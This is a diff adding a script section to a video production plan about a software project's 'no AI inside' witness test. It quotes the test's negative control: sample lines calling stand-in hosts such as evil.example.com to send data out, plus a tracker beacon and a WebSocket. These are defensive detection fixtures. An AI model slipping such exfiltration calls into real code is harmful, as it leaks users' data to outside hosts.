@@ -142,3 +142,30 @@ the clip ducks to −18 dB; the voice stops before the clip's LAST line and the 
 with four steps inside: ① real rows (0 → loud) ② shape ③ rules ④ **red control: break a copy → must FAIL** → `VERDICT line §WITNESS_… pass=7 fail=0 ran=8`
 → `GITHUB (public repo · 1,792 witness files · npm test · every PR)` → `ANY DEV: git clone · node viewer/tests/witness_….js · read the last line`.
 Est. length: clips ≈ 2:40 + voice ≈ 560 words ≈ 3:50 → ~6:30.
+
+## §SCRIPT v1.1 (red1, 2026-12-10, verbatim: *"I saved a Downloads/KasparovDeepBlue.jpg. About last card can we show a simple script that checks for
+backdoors or call out?"*)
+- **Card 6 picture** = `~/Videos/film_assets/drift_pd/KasparovDeepBlue.jpg` (copied from Downloads; 1280×720; a YouTube-style "GAME ONE · KASPAROV VS
+  DEEPBLUE" thumbnail by a third party — glimpse only, credit strap "image: as found online", no claim taken from its text).
+- **New card 10b — "WHAT IT WON'T DO" (before the mantra), the backdoor / call-out check.** Not a new demo script: the REAL one exists —
+  bim-ootb `viewer/tests/witness_no_ai_inside.js` (458 lines, spec `prompts/NO_AI_INSIDE_WITNESS.md`), read first-hand 2026-12-10 from branch
+  `origin/test/no-ai-inside-witness-p0`. Its negative control is the card: five lines a backdoor would need, written to a temp file, which the
+  SAME scanner must catch, or the witness reports itself WRONG:
+  ```
+  fetch('https://api.openai.com/v1/chat/completions', {method:'POST'})   → caught: AI endpoint
+  import Anthropic from '@anthropic-ai/sdk'                              → caught: AI library
+  fetch('https://evil.example.com/x?d=' + data)                          → caught: data sent out
+  navigator.sendBeacon('//track.evil.example.net/b', blob)               → caught: tracker
+  new WebSocket('wss://evil.example.com/ws')                             → caught: open line out
+  ```
+  Then the same scan runs on every shipped file, plus a live run with the network watched (a secret marker is put in a test file; it must never
+  appear in any request), plus the same input twice → same output. Verdict line `§NOAI_VERDICT verdict=…`.
+  Its record (spec §8): 2026-10-02 it **caught the author** — a GoatCounter visitor counter loading in the viewer (removed; red1 kept it on the landing
+  page only, disclosed: allowlist line 41-42 of the witness). 2026-10-27 run: `llm_hits=0`, C2 network PASS (304 requests, 0 leaks), C3 determinism PASS,
+  C1 FAIL on 15 un-listed reference URLs (citations/schema strings, not requests; a scanner limit the spec states).
+  Voice idea: M: Here is what a backdoor needs. Five lines. A call to an AI. An AI library. Data sent out. A tracker. An open line. · F: And? · M: The check
+  must catch all five, or it calls itself broken. Then it reads every file we ship. And watches the network while the app runs. · F: Ever caught
+  anything? · M: Me. A visitor counter, in the viewer. It came out. · (beat) · M: No AI found. Not once.
+- ⛔ **Before this card can be voiced (build step, not a question):** PR bim-ootb #2408 ("Witness: no_ai_inside lands on main") is still OPEN since
+  2026-10-27, so the file a developer would check out is NOT on `main`. Sync it with main, re-run (no GPU: it uses software rendering), read the log,
+  merge; the card then quotes THAT run's verdict line, whatever it says. If C1 still FAILs on citation strings, the voice says so plainly.
